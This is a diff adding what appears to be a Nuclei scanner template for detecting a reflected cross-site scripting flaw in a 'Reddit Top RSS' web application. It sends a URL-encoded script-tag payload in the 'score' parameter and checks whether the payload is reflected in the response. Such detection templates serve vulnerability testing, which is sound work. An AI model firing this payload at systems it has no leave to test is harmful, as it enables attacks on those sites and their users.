@@ -1,0 +1,28 @@
+id: reddittop-rss-xss
+info:
+  name: Reddit Top RSS - Cross-Site Scripting
+  severity: high
+  tags:
+  - reddit
+  - rss
+  - xss
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/?subreddit=news&score=2134%22%3E%3Cscript%3Ealert%28document.domain%29%3C%2Fscript%3E'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: or
+    words:
+    - value="2134"><script>alert(document.domain)</script>" min="0"
+  - type: word
+    part: header
+    condition: or
+    words:
+    - text/html
+  - type: status
+    status:
+    - 200
